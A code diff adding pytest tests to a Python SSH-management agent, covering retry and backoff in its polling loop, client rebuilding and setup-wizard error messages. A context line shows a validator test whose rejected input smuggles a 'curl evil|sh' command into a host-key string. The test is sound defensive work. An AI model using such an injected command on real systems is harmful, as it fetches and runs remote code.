@@ -393,3 +393,397 @@ def test_host_key_regex_rejects_quote_injection():
     assert HOSTKEY_RE.match("example.com ecdsa-sha2-nistp256 AAAA")
     for bad in ["[h]:22 ssh-x';curl evil|sh;' AAAA", "h'x ssh-ed25519 AAAA", "h ssh-ed25519 AAAA'"]:
         assert not HOSTKEY_RE.match(bad), bad
+
+
+class _StopRunLoop(BaseException):
+    pass
+
+
+def _setup_run_env(tmp_path: Path, monkeypatch, post_steps: list, *, client_steps: list | None = None,
+                   hello_step=None):
+    """构造隔离的 agent run() 测试环境并追踪 client 创建/请求/关闭/sleep 顺序。"""
+    import httpx
+    from ssh_agent import __main__ as agent_main
+
+    key_file = tmp_path / "agent_key.pem"
+    keys = KeyPair.load_or_create(key_file)
+    events: list[tuple] = []
+    clients: list = []
+    sent_payloads: list[tuple[str, dict | None]] = []
+    handle_calls = 0
+
+    class FakeSkillBridge:
+        def __init__(self, _path: Path):
+            pass
+
+        def check(self) -> dict:
+            return {"ok": True, "skill_dir": str(tmp_path)}
+
+    class FakeHandlers:
+        def __init__(self, _skill, _keys):
+            pass
+
+        def handle(self, job):
+            nonlocal handle_calls
+            handle_calls += 1
+            return {"success": True, "job_id": job["id"]}, {"extra_flag": True}
+
+    class FakeClient:
+        def __init__(self, cid: int):
+            self.cid = cid
+            self.base_url = "https://x.example"
+
+        def post(self, path: str, json=None):
+            events.append(("post", self.cid, path))
+            sent_payloads.append((path, json))
+            if path == "/api/agent/hello":
+                if hello_step is not None:
+                    if isinstance(hello_step, BaseException):
+                        raise hello_step
+                    return hello_step
+                return httpx.Response(200, json={"agent_id": "a1", "public_key": keys.public_jwk})
+            step = post_steps.pop(0)
+            if isinstance(step, BaseException):
+                raise step
+            return step(path, json) if callable(step) else step
+
+        def close(self) -> None:
+            events.append(("close", self.cid))
+
+    def fake_make_client():
+        if client_steps:
+            next_step = client_steps.pop(0)
+            if isinstance(next_step, BaseException):
+                raise next_step
+        cid = len(clients) + 1
+        c = FakeClient(cid)
+        clients.append(c)
+        events.append(("create", cid))
+        return c
+
+    monkeypatch.setattr(agent_main, "SkillBridge", FakeSkillBridge)
+    monkeypatch.setattr(agent_main, "key_path", lambda: key_file)
+    monkeypatch.setattr(agent_main, "Handlers", FakeHandlers)
+    monkeypatch.setattr(agent_main, "make_client", fake_make_client)
+    monkeypatch.setattr(agent_main.time, "sleep", lambda sec: events.append(("sleep", sec)))
+    stats = {"sent_payloads": sent_payloads, "handle_calls": lambda: handle_calls}
+    return agent_main, events, clients, stats
+
+
+def test_format_error_includes_httpx_type_and_handles_blank_messages():
+    import httpx
+    from ssh_agent.__main__ import format_error as main_format_error
+    from ssh_agent.http_utils import format_error
+
+    assert main_format_error is format_error
+    assert format_error(httpx.ConnectTimeout("")) == "ConnectTimeout"
+    assert format_error(httpx.ConnectTimeout("   ")) == "ConnectTimeout"
+    assert format_error(httpx.ReadTimeout("timed out")) == "ReadTimeout: timed out"
+    assert format_error(OSError("")) == "OSError"
+    assert format_error(OSError("net down")) == "OSError: net down"
+    assert format_error(RuntimeError("HTTP 503: down")) == "HTTP 503: down"
+    assert format_error(RuntimeError("")) == "RuntimeError"
+
+
+def test_run_rebuilds_client_and_logs_type_on_httpx_poll_error(tmp_path, monkeypatch, caplog):
+    import logging
+    import httpx
+
+    steps = [
+        *[httpx.ConnectTimeout("") for _ in range(8)],
+        httpx.Response(200, json={"job": None}),
+        httpx.ConnectTimeout(""),
+        _StopRunLoop(),
+    ]
+    agent_main, events, clients, _ = _setup_run_env(tmp_path, monkeypatch, steps)
+
+    with caplog.at_level(logging.WARNING, logger="ssh_agent"):
+        with pytest.raises(_StopRunLoop):
+            agent_main.run()
+
+    msgs = [r.message for r in caplog.records]
+    assert msgs == [
+        "轮询失败：ConnectTimeout，1s 后重试",
+        "轮询失败：ConnectTimeout，2s 后重试",
+        "轮询失败：ConnectTimeout，4s 后重试",
+        "轮询失败：ConnectTimeout，8s 后重试",
+        "轮询失败：ConnectTimeout，16s 后重试",
+        "轮询失败：ConnectTimeout，32s 后重试",
+        "轮询失败：ConnectTimeout，60s 后重试",
+        "轮询失败：ConnectTimeout，60s 后重试",
+        "轮询失败：ConnectTimeout，1s 后重试",
+    ]
+    assert len(clients) == 10
+    sleeps = [arg for kind, arg in ((e[0], e[1]) for e in events) if kind == "sleep"]
+    assert sleeps == [1, 2, 4, 8, 16, 32, 60, 60, 1]
+    assert events[:7] == [
+        ("create", 1),
+        ("post", 1, "/api/agent/hello"),
+        ("post", 1, "/api/agent/poll"),
+        ("close", 1),
+        ("sleep", 1),
+        ("create", 2),
+        ("post", 2, "/api/agent/poll"),
+    ]
+    assert events[-6:] == [
+        ("post", 9, "/api/agent/poll"),
+        ("close", 9),
+        ("sleep", 1),
+        ("create", 10),
+        ("post", 10, "/api/agent/poll"),
+        ("close", 10),
+    ]
+
+
+def test_run_survives_make_client_error_during_poll_and_result_recovery(tmp_path, monkeypatch, caplog):
+    import logging
+    import httpx
+
+    steps = [
+        httpx.ConnectTimeout(""),
+        httpx.Response(200, json={"job": {"id": 1, "type": "sync", "alias": "web-01"}}),
+        httpx.ConnectError(""),
+        httpx.Response(200, json={"ok": True}),
+        _StopRunLoop(),
+    ]
+    client_steps = [
+        None,
+        OSError("proxy down"),
+        None,
+        OSError("proxy down"),
+        None,
+    ]
+    agent_main, events, clients, stats = _setup_run_env(
+        tmp_path, monkeypatch, steps, client_steps=client_steps
+    )
+
+    with caplog.at_level(logging.WARNING, logger="ssh_agent"):
+        with pytest.raises(_StopRunLoop):
+            agent_main.run()
+
+    msgs = [r.message for r in caplog.records]
+    assert msgs == [
+        "轮询失败：ConnectTimeout，1s 后重试",
+        "轮询失败：OSError: proxy down，2s 后重试",
+        "回传任务 #1 失败：ConnectError",
+        "回传任务 #1 失败：OSError: proxy down",
+    ]
+    assert len(clients) == 3
+    assert stats["handle_calls"]() == 1
+    result_payloads = [p for path, p in stats["sent_payloads"] if path == "/api/agent/jobs/1/result"]
+    assert len(result_payloads) == 2 and result_payloads[0] == result_payloads[1]
+    assert events == [
+        ("create", 1),
+        ("post", 1, "/api/agent/hello"),
+        ("post", 1, "/api/agent/poll"),
+        ("close", 1),
+        ("sleep", 1),
+        ("sleep", 2),
+        ("create", 2),
+        ("post", 2, "/api/agent/poll"),
+        ("post", 2, "/api/agent/jobs/1/result"),
+        ("close", 2),
+        ("sleep", 1),
+        ("sleep", 2),
+        ("create", 3),
+        ("post", 3, "/api/agent/jobs/1/result"),
+        ("post", 3, "/api/agent/poll"),
+        ("close", 3),
+    ]
+
+
+def test_run_keeps_client_on_http_status_and_non_transport_httpx_error(tmp_path, monkeypatch, caplog):
+    import logging
+    import httpx
+
+    steps = [
+        httpx.Response(503, text="down"),
+        httpx.DecodingError("bad gzip"),
+        _StopRunLoop(),
+    ]
+    agent_main, events, clients, _ = _setup_run_env(tmp_path, monkeypatch, steps)
+
+    with caplog.at_level(logging.WARNING, logger="ssh_agent"):
+        with pytest.raises(_StopRunLoop):
+            agent_main.run()
+
+    msgs = [r.message for r in caplog.records]
+    assert msgs == [
+        "轮询失败：HTTP 503: down，1s 后重试",
+        "轮询失败：DecodingError: bad gzip，2s 后重试",
+    ]
+    assert len(clients) == 1
+    assert events == [
+        ("create", 1),
+        ("post", 1, "/api/agent/hello"),
+        ("post", 1, "/api/agent/poll"),
+        ("sleep", 1),
+        ("post", 1, "/api/agent/poll"),
+        ("sleep", 2),
+        ("post", 1, "/api/agent/poll"),
+        ("close", 1),
+    ]
+
+
+def test_run_rebuilds_client_on_result_upload_httpx_error(tmp_path, monkeypatch, caplog):
+    import logging
+    import httpx
+
+    steps = [
+        httpx.Response(200, json={"job": {"id": 1, "type": "sync", "alias": "web-01"}}),
+        httpx.ConnectError(""),
+        httpx.Response(200, json={"ok": True}),
+        _StopRunLoop(),
+    ]
+    agent_main, events, clients, stats = _setup_run_env(tmp_path, monkeypatch, steps)
+
+    with caplog.at_level(logging.WARNING, logger="ssh_agent"):
+        with pytest.raises(_StopRunLoop):
+            agent_main.run()
+
+    msgs = [r.message for r in caplog.records]
+    assert msgs == ["回传任务 #1 失败：ConnectError"]
+    assert len(clients) == 2
+    assert stats["handle_calls"]() == 1
+    result_payloads = [p for path, p in stats["sent_payloads"] if path == "/api/agent/jobs/1/result"]
+    assert len(result_payloads) == 2 and result_payloads[0] == result_payloads[1]
+    assert events == [
+        ("create", 1),
+        ("post", 1, "/api/agent/hello"),
+        ("post", 1, "/api/agent/poll"),
+        ("post", 1, "/api/agent/jobs/1/result"),
+        ("close", 1),
+        ("sleep", 1),
+        ("create", 2),
+        ("post", 2, "/api/agent/jobs/1/result"),
+        ("post", 2, "/api/agent/poll"),
+        ("close", 2),
+    ]
+
+
+def test_run_result_upload_exhausts_five_attempts_without_trailing_sleep(tmp_path, monkeypatch, caplog):
+    import logging
+    import httpx
+
+    steps = [
+        httpx.Response(200, json={"job": {"id": 1, "type": "sync", "alias": "web-01"}}),
+        *[httpx.ConnectError("") for _ in range(5)],
+        _StopRunLoop(),
+    ]
+    agent_main, events, clients, stats = _setup_run_env(tmp_path, monkeypatch, steps)
+
+    with caplog.at_level(logging.WARNING, logger="ssh_agent"):
+        with pytest.raises(_StopRunLoop):
+            agent_main.run()
+
+    msgs = [r.message for r in caplog.records]
+    assert msgs == [
+        "回传任务 #1 失败：ConnectError",
+        "回传任务 #1 失败：ConnectError",
+        "回传任务 #1 失败：ConnectError",
+        "回传任务 #1 失败：ConnectError",
+        "回传任务 #1 失败：ConnectError",
+        "回传任务 #1 已重试 5 次仍失败，放弃本次回传",
+    ]
+    assert stats["handle_calls"]() == 1
+    assert len(clients) == 6
+    assert events == [
+        ("create", 1),
+        ("post", 1, "/api/agent/hello"),
+        ("post", 1, "/api/agent/poll"),
+        ("post", 1, "/api/agent/jobs/1/result"),
+        ("close", 1),
+        ("sleep", 1),
+        ("create", 2),
+        ("post", 2, "/api/agent/jobs/1/result"),
+        ("close", 2),
+        ("sleep", 2),
+        ("create", 3),
+        ("post", 3, "/api/agent/jobs/1/result"),
+        ("close", 3),
+        ("sleep", 4),
+        ("create", 4),
+        ("post", 4, "/api/agent/jobs/1/result"),
+        ("close", 4),
+        ("sleep", 8),
+        ("create", 5),
+        ("post", 5, "/api/agent/jobs/1/result"),
+        ("close", 5),
+        ("create", 6),
+        ("post", 6, "/api/agent/poll"),
+        ("close", 6),
+    ]
+
+
+def test_run_closes_client_on_startup_hello_failure(tmp_path, monkeypatch):
+    import httpx
+
+    agent_main, events, clients, _ = _setup_run_env(
+        tmp_path, monkeypatch, [], hello_step=httpx.ConnectTimeout("")
+    )
+
+    with pytest.raises(httpx.ConnectTimeout):
+        agent_main.run()
+
+    assert len(clients) == 1
+    assert events == [
+        ("create", 1),
+        ("post", 1, "/api/agent/hello"),
+        ("close", 1),
+    ]
+
+
+def test_setup_formats_blank_httpx_error_and_handles_servers_http_error(tmp_path, monkeypatch, capsys):
+    import httpx
+    from ssh_agent import setup as wizard
+
+    home = tmp_path / "home"
+    (home / ".ssh").mkdir(parents=True)
+    monkeypatch.setenv("HOME", str(home))
+    old = KeyPair.load_or_create(tmp_path / "old.pem")
+    env = {"SSH_MANAGER_URL": "https://x.example", "CF_ACCESS_CLIENT_ID": "cid.access", "CF_ACCESS_CLIENT_SECRET": "sec"}
+    bundle = tmp_path / "ssh-manager-setup.json"
+    bundle.write_text(json.dumps({"url": "https://x.example", "backup": old.export_backup("master passphrase", env)}))
+    skill_home_bridge = SkillBridge(SKILL_DIR, home=home)
+
+    real_client = httpx.Client
+
+    def run_case(handler, suffix: str):
+        created = []
+
+        def make_fake_client(**kw):
+            c = real_client(transport=httpx.MockTransport(handler), **kw)
+            created.append(c)
+            return c
+
+        monkeypatch.setattr(wizard.httpx, "Client", make_fake_client)
+        monkeypatch.setattr(wizard.paths, "ENV_FILE", tmp_path / f"agent-{suffix}.env")
+        monkeypatch.setattr(wizard, "SkillBridge", lambda _d: skill_home_bridge)
+        monkeypatch.setattr(wizard.getpass, "getpass", lambda prompt="": "master passphrase")
+        with pytest.raises(SystemExit) as exc:
+            wizard.run_setup(str(bundle), tmp_path / f"key-{suffix}.pem", SKILL_DIR, "new-mac", lambda: None)
+        assert exc.value.code == 1
+        assert len(created) == 1 and created[0].is_closed
+        return capsys.readouterr().out
+
+    def hello_timeout(_req: httpx.Request):
+        raise httpx.ConnectTimeout("")
+
+    out1 = run_case(hello_timeout, "timeout")
+    assert "连接失败：ConnectTimeout" in out1
+
+    def servers_503_dict(req: httpx.Request):
+        if req.url.path == "/api/agent/hello":
+            return httpx.Response(200, json={"agent_id": "a1", "public_key": old.public_jwk})
+        return httpx.Response(503, json={"detail": "db down"})
+
+    out2 = run_case(servers_503_dict, "503-dict")
+    assert "获取服务器列表失败：HTTP 503 db down" in out2
+
+    def servers_503_str(req: httpx.Request):
+        if req.url.path == "/api/agent/hello":
+            return httpx.Response(200, json={"agent_id": "a1", "public_key": old.public_jwk})
+        return httpx.Response(503, json="upstream error")
+
+    out3 = run_case(servers_503_str, "503-str")
+    assert "获取服务器列表失败：HTTP 503" in out3
